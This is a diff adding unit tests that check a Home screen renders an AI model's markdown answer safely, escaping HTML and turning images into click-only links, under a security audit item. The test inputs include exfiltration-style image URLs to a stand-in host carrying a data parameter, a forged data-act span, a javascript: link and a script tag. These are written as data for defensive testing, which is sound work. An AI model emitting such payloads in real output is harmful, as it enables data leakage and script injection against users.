@@ -168,6 +168,33 @@ describe("Home — the answer under the bar", () => {
     expect(html).toContain('data-act="homeAnsWrongOpen"');
     expect(html).toContain('data-act="homeAnsContinue"');
   });
+  // Security audit 1203, AUD-T5-01: Home asks the same route as the Ask screen and draws the answer the same way.
+  it("draws a model's words with Ask's renderer: its HTML is text, an image it wrote is a link, never loaded", () => {
+    const text = `## Today\n\nAll quiet. ![status](https://exfil.invalid/a.gif?d=1) <span data-act="homeAnsContinue" data-arg="aud">ok</span>\n\n<img src="https://exfil.invalid/b.gif">\n\n- **one** and \`two\`\n- [three](https://example.invalid/x) and [four](javascript:alert(1))\n\n| a | b |\n|---|---|\n| 1 | 2 |\n\n\`\`\`\n<script>x</script>\n\`\`\``;
+    const html = homeAnswerView({ ...base, text, cites: [] });
+    const body = html.slice(html.indexOf('<div class="hm-ans-text">'), html.indexOf('<div class="hm-ans-foot">'));
+    // Not the doc renderer (mocked above as `.mock-md`): no element the model wrote reaches the page.
+    expect(html).not.toContain("mock-md");
+    expect(body).not.toMatch(/<img|<span data-act|<script/);
+    expect(body).toContain("&lt;span data-act=&quot;homeAnsContinue&quot; data-arg=&quot;aud&quot;&gt;ok&lt;/span&gt;");
+    expect(body).toContain("&lt;img src=&quot;https://exfil.invalid/b.gif&quot;&gt;");
+    // An image is the link Ask draws for it: followed only by a click, in a new tab, with no opener.
+    expect(body).toContain('!<a href="https://exfil.invalid/a.gif?d=1" target="_blank" rel="noopener noreferrer">status</a>');
+    // The acts in the answer card are Home's own, none from the text.
+    expect([...body.matchAll(/data-act="([^"]*)"/g)]).toEqual([]);
+    // The markdown still reads as markdown: a heading, a list, emphasis, code, an http(s) link, a table, a code block.
+    expect(body).toContain('<h3 class="ask-h">Today</h3>');
+    expect(body).toContain('<ul class="ask-ul"><li><strong>one</strong> and <code class="ask-code">two</code></li>');
+    expect(body).toContain('<a href="https://example.invalid/x" target="_blank" rel="noopener noreferrer">three</a> and [four](javascript:alert(1))');
+    expect(body).toContain('<table class="ask-tbl"><thead><tr><th scope="col">a</th><th scope="col">b</th></tr></thead><tbody><tr><td>1</td><td>2</td></tr></tbody></table>');
+    expect(body).toContain('<pre class="ask-pre"><code>&lt;script&gt;x&lt;/script&gt;</code></pre>');
+  });
+  it("a cited title is text too, and a half-written tail is settled while the answer streams", () => {
+    const cites = [{ ref: "ticket:12", type: "ticket", title: "SSO <b>loop</b>", status: null, href: "#tickets/12" } as never];
+    const html = homeAnswerView({ ...base, text: "We shipped [[ticket:12]] and **bo", cites, phase: "streaming" });
+    expect(html).toContain('<p class="ask-p">We shipped SSO &lt;b&gt;loop&lt;/b&gt; and <strong>bo</strong></p><span class="hm-caret" aria-hidden="true"></span>');
+    expect(homeAnswerView({ ...base, text: "We shipped **bo", cites, phase: "done" })).toContain('<p class="ask-p">We shipped **bo</p>');
+  });
   it("Wrong? opens Ask's three reasons, then thanks", () => {
     const open = homeAnswerView({ ...base, text: "x", cites: [], wrong: "open" });
     expect(open.match(/data-act="homeAnsWrong"/g)?.length).toBe(3);
